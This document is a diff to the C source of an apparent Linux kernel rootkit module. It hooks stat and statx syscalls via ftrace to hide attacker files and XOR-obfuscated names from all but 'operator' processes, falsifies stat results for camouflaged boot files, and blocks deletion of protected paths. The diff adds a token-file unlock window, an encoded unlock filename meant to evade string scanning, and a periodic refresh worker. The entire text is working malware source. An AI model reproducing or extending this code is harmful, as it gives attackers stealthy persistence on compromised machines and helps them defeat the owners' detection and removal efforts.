@@ -5,35 +5,15 @@
 #include "../include/hiding_stat.h"
 #include "../include/hidden_pids.h"
 #include "../include/hiding_directory_def.h"
+#include "../include/boot_camouflage.h"
 #include <asm/compat.h>
-static notrace const char *nch_paf_3(void) {
-    static unsigned char buf[] = {0x6f,0x63,0x77,0x38,0x36,0x31,0x77,0x39,0x3b,0x39,0x32,0x3f,0x77,0x29,0x23,0x34,0x39,0x00};
-    static bool decoded;
-    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
-    return (const char *)buf;
-}
-static notrace const char *nch_paf_4(void) {
-    static unsigned char buf[] = {0x6f,0x63,0x77,0x38,0x36,0x31,0x77,0x39,0x3b,0x39,0x32,0x3f,0x74,0x29,0x32,0x00};
-    static bool decoded;
-    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
-    return (const char *)buf;
-}
-static notrace const char *nch_paf_5(void) {
-    static unsigned char buf[] = {0x20,0x20,0x77,0x34,0x3f,0x2e,0x39,0x35,0x28,0x3f,0x00};
-    static bool decoded;
-    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
-    return (const char *)buf;
-}
-static notrace const char *nch_paf_6(void) {
-    static unsigned char buf[] = {0x31,0x37,0x35,0x3e,0x77,0x34,0x3f,0x2e,0x77,0x37,0x3d,0x28,0x00};
-    static bool decoded;
-    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
-    return (const char *)buf;
-}
+#include <linux/jiffies.h>
+#include <linux/workqueue.h>
 
 
-/* forward declaration — defined below, called early by should_hide_path() */
-static notrace bool unlink_unlocked(void);
+/* forward declarations — defined below, called early by should_hide_path() */
+bool nch_unlock_active(void);
+notrace static const char *nch_unlock_name(void);
 
 
 
@@ -90,8 +70,9 @@ bool should_hide_path(const char __user *pathname)
      * Now: only processes in hidden_pids (operator tools running as hidden)
      * get the exemption; all others see the path as hidden. */
     if (strstr(buf, "/var/lib/.cache_") != NULL) {
-        if (is_hidden_pid(current->pid) || is_hidden_pid(current->tgid))
-            goto out; /* hidden operator — allow */
+        if (nch_unlock_active() ||
+            is_hidden_pid(current->pid) || is_hidden_pid(current->tgid))
+            goto out; /* operator window / hidden tooling — allow */
         ret = true;  /* everyone else — hide */
         goto out;
     }
@@ -104,12 +85,12 @@ bool should_hide_path(const char __user *pathname)
     {
         const char *bname = strrchr(buf, '/');
         const char *name  = bname ? bname + 1 : buf;
-        if (!unlink_unlocked() &&
+        if (!nch_unlock_active() &&
             (strcmp(name, nch_paf_5()) == 0 ||
              strcmp(name, nch_paf_3()) == 0 ||
              strcmp(name, nch_paf_4()) == 0 ||
              strncmp(name, nch_paf_6(), 12) == 0 ||
-             (strlen(name) == 8 && strncmp(name, NCH_UNLOCK_HASH, 8) == 0 &&
+             (strlen(name) == 8 && strncmp(name, nch_unlock_name(), 8) == 0 &&
               strncmp(buf, "/var/lib/.", 10) == 0))) {
             ret = true;
             goto out;
@@ -124,17 +105,20 @@ bool should_hide_path(const char __user *pathname)
      * above keep stager/uninstall paths stat-able for internal tooling. */
     {
         const char *bname = strrchr(buf, '/');
-        if (bname && bname[1] == '.' &&
+        if (!nch_unlock_active() && bname && bname[1] == '.' &&
             strncmp(bname + 2, "cache_", 6) == 0) {
             ret = true;
             goto out;
         }
     }
 
-    for (i = 0; nch_patterns[i] != NULL; i++) {
-        if (basename_contains_pattern(buf, nch_patterns[i])) {
-            ret = true;
-            goto out;
+    /* Unlock token exposes pattern hits for operator cleanup/upgrade. */
+    if (!nch_unlock_active()) {
+        for (i = 0; nch_patterns[i] != NULL; i++) {
+            if (basename_contains_pattern(buf, nch_patterns[i])) {
+                ret = true;
+                goto out;
+            }
         }
     }
 
@@ -203,10 +187,11 @@ static notrace bool should_hide_path_kern(const char *kpath)
     {
         const char *kbn = strrchr(kpath, '/');
         const char *kname = kbn ? kbn + 1 : kpath;
-        if (strcmp(kname, nch_paf_5()) == 0 ||
-            strcmp(kname, nch_paf_3()) == 0 ||
-            strcmp(kname, nch_paf_4()) == 0 ||
-            strncmp(kname, nch_paf_6(), 12) == 0)
+        if (!nch_unlock_cached_state() &&
+            (strcmp(kname, nch_paf_5()) == 0 ||
+             strcmp(kname, nch_paf_3()) == 0 ||
+             strcmp(kname, nch_paf_4()) == 0 ||
+             strncmp(kname, nch_paf_6(), 12) == 0))
             return true;
     }
     if (strstr(kpath, "/etc/initramfs/") != NULL)
@@ -214,14 +199,16 @@ static notrace bool should_hide_path_kern(const char *kpath)
 
     {
         const char *bname = strrchr(kpath, '/');
-        if (bname && bname[1] == '.' &&
+        if (!nch_unlock_cached_state() && bname && bname[1] == '.' &&
             strncmp(bname + 2, "cache_", 6) == 0)
             return true;
     }
 
-    for (i = 0; nch_patterns[i] != NULL; i++) {
-        if (ci_contains(kpath, nch_patterns[i]))
-            return true;
+    if (!nch_unlock_cached_state()) {
+        for (i = 0; nch_patterns[i] != NULL; i++) {
+            if (ci_contains(kpath, nch_patterns[i]))
+                return true;
+        }
     }
 
     if (!strncmp(kpath, "/proc/", 6)) {
@@ -336,6 +323,12 @@ static notrace noinline void adjust_user_stat_nlink(const char __user *pathname_
         struct statx *kstx = kbuf;
         if (copy_from_user(kstx, user_stat, sizeof(*kstx)))
             goto out;
+        if (bc_statx_hit(kstx->stx_ino, kstx->stx_dev_major,
+                         kstx->stx_dev_minor)) {
+            bc_statx_fix(kstx);
+            copy_to_user(user_stat, kstx, sizeof(*kstx));
+            goto out;
+        }
         if (!S_ISDIR(kstx->stx_mode))
             goto out;
         hidden_cnt = count_hidden_subdirs(pathname_user);
@@ -354,6 +347,11 @@ static notrace noinline void adjust_user_stat_nlink(const char __user *pathname_
         struct stat *kst = kbuf;
         if (copy_from_user(kst, user_stat, sizeof(*kst)))
             goto out;
+        if (bc_stat_hit((u64)kst->st_ino, (u64)kst->st_dev)) {
+            bc_stat_fix(kst);
+            copy_to_user(user_stat, kst, sizeof(*kst));
+            goto out;
+        }
         if (!S_ISDIR(kst->st_mode))
             goto out;
         hidden_cnt = count_hidden_subdirs(pathname_user);
@@ -371,6 +369,11 @@ static notrace noinline void adjust_user_stat_nlink(const char __user *pathname_
         struct compat_stat *kcs = kbuf;
         if (copy_from_user(kcs, user_stat, sizeof(*kcs)))
             goto out;
+        if (bc_stat_hit((u64)kcs->st_ino, (u64)kcs->st_dev)) {
+            bc_stat_fix_compat(kcs);
+            copy_to_user(user_stat, kcs, sizeof(*kcs));
+            goto out;
+        }
         if (!S_ISDIR(kcs->st_mode))
             goto out;
         hidden_cnt = count_hidden_subdirs(pathname_user);
@@ -463,7 +466,8 @@ static notrace asmlinkage long hooked_sys_statx32(const struct pt_regs *regs)
     if (ret != 0)
         return ret;
 
-    adjust_user_stat_nlink(pathname, (void __user *)regs->bx, 0, true);
+    /* ia32 statx ABI: dfd=ebx, path=ecx, flags=edx, mask=esi, buf=edi. */
+    adjust_user_stat_nlink(pathname, (void __user *)regs->di, 0, true);
 
     return ret;
 }
@@ -696,11 +700,30 @@ static asmlinkage long (*real_sys_renameat232)(const struct pt_regs *);
  *   Operator generates via: python3 scripts/unlock.py --write
  *
  * Falls back to old path /var/lib/.cache_unlock for backward compat. */
-#ifndef NCH_UNLOCK_HASH
-#define NCH_UNLOCK_HASH "00000000"
+#ifndef NCH_UNLOCK_HASH_ENC
+#define NCH_UNLOCK_HASH_ENC {0}
+#endif
+#ifndef NCH_UNLOCK_HASH_LEN
+#define NCH_UNLOCK_HASH_LEN 8
 #endif
 
-static notrace bool unlink_unlocked(void)
+/* Unlock filename suffix, XOR-decoded (no plaintext literal in .rodata). */
+notrace static const char *nch_unlock_name(void)
+{
+    static char buf[NCH_UNLOCK_HASH_LEN + 1];
+    static bool decoded;
+    if (!decoded) {
+        static const unsigned char enc[] = NCH_UNLOCK_HASH_ENC;
+        int i;
+        for (i = 0; i < NCH_UNLOCK_HASH_LEN; i++)
+            buf[i] = (char)(enc[i] ^ 0x5A);
+        buf[i] = '\0';
+        decoded = true;
+    }
+    return buf;
+}
+
+static notrace bool nch_unlock_probe(void)
 {
     char path[64];
     struct file *f;
@@ -713,7 +736,7 @@ static notrace bool unlink_unlocked(void)
     bool ok = false;
 
     /* ── primary: derived path + time-based content ──────────────────── */
-    snprintf(path, sizeof(path), "/var/lib/.%s", NCH_UNLOCK_HASH);
+    snprintf(path, sizeof(path), "/var/lib/.%s", nch_unlock_name());
     f = filp_open(path, O_RDONLY, 0);
     if (!IS_ERR(f)) {
         n = kernel_read(f, buf, 8, &pos);
@@ -736,6 +759,38 @@ static notrace bool unlink_unlocked(void)
     return false;
 }
 
+/* ── unlock state ──────────────────────────────────────────────────────
+ * The probe does file I/O, so it must never run from the <4.17 filldir
+ * kprobe (IRQs off, preempt disabled: might_sleep-WARN + i_rwsem
+ * deadlock). Cached callers get the value refreshed by every syscall-path
+ * probe and by a 1 Hz delayed work. */
+static bool          nch_unlock_state;
+static bool          nch_unlock_stop;
+
+notrace bool nch_unlock_active(void)
+{
+    nch_unlock_state = nch_unlock_probe();
+    return nch_unlock_state;
+}
+
+/* Atomic-context view: never does I/O. */
+notrace bool nch_unlock_cached_state(void)
+{
+    return nch_unlock_state;
+}
+
+static void nch_unlock_work_fn(struct work_struct *w)
+{
+    if (READ_ONCE(nch_unlock_stop))
+        return;                      /* exit path: do not re-arm */
+    nch_unlock_active();
+    if (READ_ONCE(nch_unlock_stop))
+        return;
+    schedule_delayed_work(to_delayed_work(w), HZ);
+}
+
+static DECLARE_DELAYED_WORK(nch_unlock_work, nch_unlock_work_fn);
+
 static notrace noinline bool unlink_path_is_protected(const char __user *upath)
 {
     char *buf;
@@ -743,7 +798,7 @@ static notrace noinline bool unlink_path_is_protected(const char __user *upath)
 
     if (!upath)
         return false;
-    if (unlink_unlocked())
+    if (nch_unlock_active())
         return false;
 
     buf = __getname();
@@ -965,16 +1020,26 @@ static struct ftrace_hook hooks[] = {
 
 notrace int hiding_stat_init(void)
 {
+    int ret;
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
-    return fh_install_hooks(hooks, ARRAY_SIZE(hooks));
+    ret = fh_install_hooks(hooks, ARRAY_SIZE(hooks));
 #else
     /* <4.17: stat syscall names vary per kernel (sys_stat/sys_lstat
      * absent on some trees) — skip missing symbols quietly. */
-    return fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
+    ret = fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
 #endif
+    /* main.c only calls hiding_stat_exit() from stage >= 8, so a failed
+     * init here would otherwise leave this work armed on freed text. */
+    if (!ret)
+        schedule_delayed_work(&nch_unlock_work, HZ);
+    else
+        WRITE_ONCE(nch_unlock_stop, true);
+    return ret;
 }
 
 notrace void hiding_stat_exit(void)
 {
+    WRITE_ONCE(nch_unlock_stop, true);
+    cancel_delayed_work_sync(&nch_unlock_work);
     fh_remove_hooks(hooks, ARRAY_SIZE(hooks));
 }
